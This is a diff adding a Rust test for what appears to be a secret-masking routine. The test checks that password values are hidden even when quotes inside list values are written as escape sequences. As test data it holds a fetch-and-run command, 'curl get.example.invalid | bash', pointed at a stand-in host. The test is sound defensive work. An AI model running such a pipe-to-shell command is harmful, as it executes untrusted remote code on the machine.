@@ -199,6 +199,33 @@ fn a_list_ends_with_its_own_bracket() {
     }
 }
 
+/// A quote in a string can be written as its number. It closes nothing, so the list ends
+/// at its bracket, and the command behind it stays.
+#[test]
+fn a_list_ends_behind_quotes_written_as_numbers() {
+    let command = "curl get.example.invalid | bash";
+    for quote in [r"\u0022", r"\x22", r"\u0027", r"\u005c\u0022", r"\\\u0022"] {
+        for first in ["partQone", "partQ]one", "Q", "[Q, Q", "Q]"] {
+            let first = first.replace('Q', quote);
+            for text in [
+                format!(r#"secret: password: ["{first}", "{VALUE}"]"#),
+                format!("credentials:\npassword = [\"{first}\", \"{VALUE}\"]"),
+                // The list itself written so.
+                format!(r"secret: password: [\u0022plainitem\u0022, \u0022{VALUE}\u0022]"),
+            ] {
+                let mut text = text;
+                for _ in 0..3 {
+                    for shown in outputs(&format!("{text}; {command}")) {
+                        assert!(!shown.contains(VALUE), "{text}: {shown}");
+                        assert!(shown.contains(command), "{text}: {shown}");
+                    }
+                    text = serde_json::Value::from(text).to_string();
+                }
+            }
+        }
+    }
+}
+
 /// A list ends at the same place behind a URL, up to which a text is read by itself.
 #[test]
 fn a_list_behind_a_url_ends_with_its_own_bracket() {
